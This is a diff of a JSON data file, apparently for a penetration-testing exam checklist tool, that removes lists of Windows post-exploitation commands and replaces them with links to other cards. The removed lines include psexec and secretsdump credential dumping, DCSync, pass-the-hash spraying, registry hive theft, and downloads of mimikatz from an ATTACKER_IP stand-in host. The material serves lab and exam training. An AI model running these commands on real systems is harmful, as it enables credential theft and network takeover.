@@ -15382,76 +15382,7 @@
     "shell": "ps"
    }
   ],
-  "alternatives": [
-   {
-    "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
-    "section": "SHELL",
-    "route": "Admin",
-    "explanation": "With the admin's password: a SYSTEM shell over SMB, no UAC in the way",
-    "env": "kali"
-   },
-   {
-    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
-    "section": "SHELL",
-    "route": "Admin",
-    "fallback": true,
-    "useWhen": "psexec is blocked - log in and right-click 'Run as administrator'",
-    "explanation": "An RDP desktop gives you an elevated cmd with ~/evil mounted as \\\\tsclient\\evil",
-    "env": "kali"
-   },
-   {
-    "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP",
-    "section": "DUMP",
-    "route": "Admin",
-    "explanation": "SAM and LSA secrets in one go. Every hash goes into Loot",
-    "env": "kali"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "ps"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Logged-on users' hashes and cleartext, the SAM and LSA secrets"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives, pull them with evil-winrm: download C:/Windows/Temp/sam (same for sys, sec), then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "ps"
-   },
-   {
-    "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' --local-auth --continue-on-success",
-    "section": "SPRAY",
-    "route": "SYSTEM",
-    "explanation": "Reused local Administrator hashes are the cheapest next box",
-    "env": "kali"
-   }
-  ],
+  "alternatives": [],
   "expected": "whoami /all ends with a Mandatory Label line: Medium Mandatory Level = user, High = elevated admin, System = SYSTEM.",
   "interpretation": "Read the label line, not the group list: an admin at Medium integrity cannot write to Program Files or read SAM until it elevates. Decide the state, click the row below, and the next card is the right one for it.",
   "decision": [
@@ -15508,7 +15439,21 @@
     "label": "PowerShell · evil-winrm"
    }
   ],
-  "forRole": "standalone"
+  "forRole": "standalone",
+  "routeLinks": {
+   "Admin": [
+    [
+     "v3-sa-postwin-standalone",
+     "Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ],
+   "SYSTEM": [
+    [
+     "v3-sa-postwin-standalone",
+     "Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ]
+  }
  },
  {
   "id": "v4-ad-state",
@@ -15559,104 +15504,6 @@
     "route": "Low-priv user",
     "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
     "shell": "ps"
-   },
-   {
-    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "section": "SHELL",
-    "route": "Local admin",
-    "explanation": "Local admin over SMB gives you a SYSTEM shell - no UAC in the way",
-    "env": "kali"
-   },
-   {
-    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "section": "SHELL",
-    "route": "Local admin",
-    "fallback": true,
-    "useWhen": "psexec is caught by AV or service creation is blocked",
-    "explanation": "Runs as your admin user instead of SYSTEM, but writes no service",
-    "env": "kali"
-   },
-   {
-    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "section": "DUMP",
-    "route": "Local admin",
-    "explanation": "SAM, LSA secrets and cached domain logons in one go. Every hash goes into Loot",
-    "env": "kali"
-   },
-   {
-    "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' --local-auth --continue-on-success",
-    "section": "SPRAY",
-    "route": "Local admin",
-    "explanation": "The local Administrator hash is often the same on every box in the set",
-    "env": "kali"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "ps"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Logged-on users' hashes and cleartext, the SAM, LSA secrets. Domain users logged on here are the prize"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives instead, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives instead, pull them with evil-winrm: download C:/Windows/Temp/sam (same for sys, sec), then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "ps"
-   },
-   {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
-    "section": "SPRAY",
-    "route": "SYSTEM",
-    "explanation": "Every domain hash you dumped, across the set and at the DC",
-    "env": "kali"
-   },
-   {
-    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP -just-dc-ntlm",
-    "section": "DUMP",
-    "route": "Domain admin",
-    "explanation": "DCSync: every domain hash from the DC, no shell needed",
-    "env": "kali"
-   },
-   {
-    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --ntds",
-    "section": "DUMP",
-    "route": "Domain admin",
-    "fallback": true,
-    "useWhen": "secretsdump's DCSync is refused",
-    "explanation": "Pulls NTDS through a shadow copy instead",
-    "env": "kali"
-   },
-   {
-    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP",
-    "section": "FLAG",
-    "route": "Domain admin",
-    "explanation": "SYSTEM shell on the DC, then: type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig - 20 points",
-    "env": "kali"
    }
   ],
   "expected": "whoami /all names the account with its machine or domain prefix, lists its groups with the integrity label, and lists its privileges. nxc prints [+] for a valid login and appends (Pwn3d!) when the account is a local admin on that host.",
@@ -15699,7 +15546,7 @@
    },
    {
     "id": "v4-ad-lowpriv",
-    "title": "Low-priv domain user: local.txt, loot, then spray & Kerberoast",
+    "title": "Low-priv domain user: loot, then spray & Kerberoast",
     "why": "low-priv domain user: loot, spray, Kerberoast"
    },
    {
@@ -15739,7 +15586,27 @@
     "label": "cmd · RDP / rev shell / psexec"
    }
   ],
-  "forRole": "ad"
+  "forRole": "ad",
+  "routeLinks": {
+   "Local admin": [
+    [
+     "v3-sa-postwin",
+     "3 Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ],
+   "SYSTEM": [
+    [
+     "v3-sa-postwin",
+     "3 Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ],
+   "Domain admin": [
+    [
+     "v4-ad-takeover",
+     "9 Domain Takeover — DCSync and every proof"
+    ]
+   ]
+  }
  },
  {
   "id": "v4-ad-lowpriv",
@@ -15748,7 +15615,7 @@
   "kind": "check",
   "env": "either",
   "workflow": true,
-  "title": "Low-priv domain user: local.txt, loot, then spray & Kerberoast",
+  "title": "Low-priv domain user: loot, then spray & Kerberoast",
   "description": "A plain user, local or domain. Two halves: what a user can read on this box right now, and - for a DOMAIN user - what the account reaches across the domain before you spend time escalating here. A domain user's value is usually in the domain, not on this box.",
   "objective": "Take everything a user can take from this host and, if the account is a domain account, from the domain, then escalate on this host with the leads that produced.",
   "commands": [
